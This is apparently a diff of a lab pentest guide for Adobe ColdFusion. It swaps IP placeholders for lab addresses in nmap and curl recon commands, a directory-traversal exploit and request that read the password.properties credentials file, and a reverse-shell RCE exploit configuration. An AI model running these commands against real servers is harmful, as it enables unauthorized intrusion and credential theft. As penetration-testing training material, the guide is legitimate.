@@ -23,7 +23,7 @@ Systematically discover and exploit Adobe ColdFusion servers. Due to their enter
 
 ```bash
 # Comprehensive port and service scanning
-nmap -p- -sV -sC --open <TARGET_IP>
+nmap -p- -sV -sC --open 172.16.5.25
 
 # Look for ColdFusion-specific ports:
 # 8500/tcp - SSL / Server communication
@@ -37,16 +37,16 @@ nmap -p- -sV -sC --open <TARGET_IP>
 
 ```bash
 # Check for ColdFusion file extensions
-curl -I http://<TARGET_IP>/index.cfm
-curl -I http://<TARGET_IP>/Application.cfm
+curl -I http://172.16.5.25/index.cfm
+curl -I http://172.16.5.25/Application.cfm
 
 # Probe default ColdFusion directories
-curl -I http://<TARGET_IP>:8500/CFIDE/
-curl -I http://<TARGET_IP>:8500/CFIDE/administrator/
-curl -I http://<TARGET_IP>:8500/cfdocs/
+curl -I http://172.16.5.25:8500/CFIDE/
+curl -I http://172.16.5.25:8500/CFIDE/administrator/
+curl -I http://172.16.5.25:8500/cfdocs/
 
 # Check HTTP Headers for ColdFusion signatures
-curl -I http://<TARGET_IP>:8500/ | grep -i "coldfusion\|x-powered-by"
+curl -I http://172.16.5.25:8500/ | grep -i "coldfusion\|x-powered-by"
 ```
 
 > [!CHECK]  
@@ -96,10 +96,10 @@ curl -I http://<TARGET_IP>:8500/ | grep -i "coldfusion\|x-powered-by"
 searchsploit -m multiple/remote/14641.py
 
 # 2. Extract the encrypted password.properties file
-python2 14641.py <TARGET_IP> 8500 "../../../../../../../../ColdFusion8/lib/password.properties"
+python2 14641.py 172.16.5.25 8500 "../../../../../../../../ColdFusion8/lib/password.properties"
 
 # Alternative manual traversal (if script fails but vuln exists)
-curl "http://<TARGET_IP>:8500/CFIDE/administrator/settings/mappings.cfm?locale=../../../../../../../../lib/password.properties%00en"
+curl "http://172.16.5.25:8500/CFIDE/administrator/settings/mappings.cfm?locale=../../../../../../../../lib/password.properties%00en"
 ```
 *💡 Pro-Tip: The extracted `password.properties` file contains the encrypted administrator password, which can be decrypted using tools like `cfdecode` or online ColdFusion password decryptors.*
 
@@ -116,9 +116,9 @@ curl "http://<TARGET_IP>:8500/CFIDE/administrator/settings/mappings.cfm?locale=.
 searchsploit -m cfm/webapps/50057.py
 
 # 2. Configure the script variables (edit 50057.py):
-# lhost = '<ATTACKER_IP>'
+# lhost = '172.16.5.200'
 # lport = 4444
-# rhost = '<TARGET_IP>'
+# rhost = '172.16.5.25'
 # rport = 8500
 
 # 3. Start netcat listener
@@ -181,7 +181,7 @@ COLDFUSION ATTACK CHAIN
 | Default Ports | `8500` (SSL/Admin), `5500` (Server Monitor) |
 | Key Directories | `/CFIDE/`, `/CFIDE/administrator/`, `/cfdocs/` |
 | File Extensions | `.cfm`, `.cfc`, `.cfml` |
-| Dir Traversal Exploit | `python2 14641.py <IP> 8500 "../../../../lib/password.properties"` |
+| Dir Traversal Exploit | `python2 14641.py 172.16.5.25 8500 "../../../../lib/password.properties"` |
 | RCE Exploit | `python3 50057.py` (FCKeditor JSP upload) |
 | Password Decryption | Use `cfdecode` or online ColdFusion hash decryptors |
 
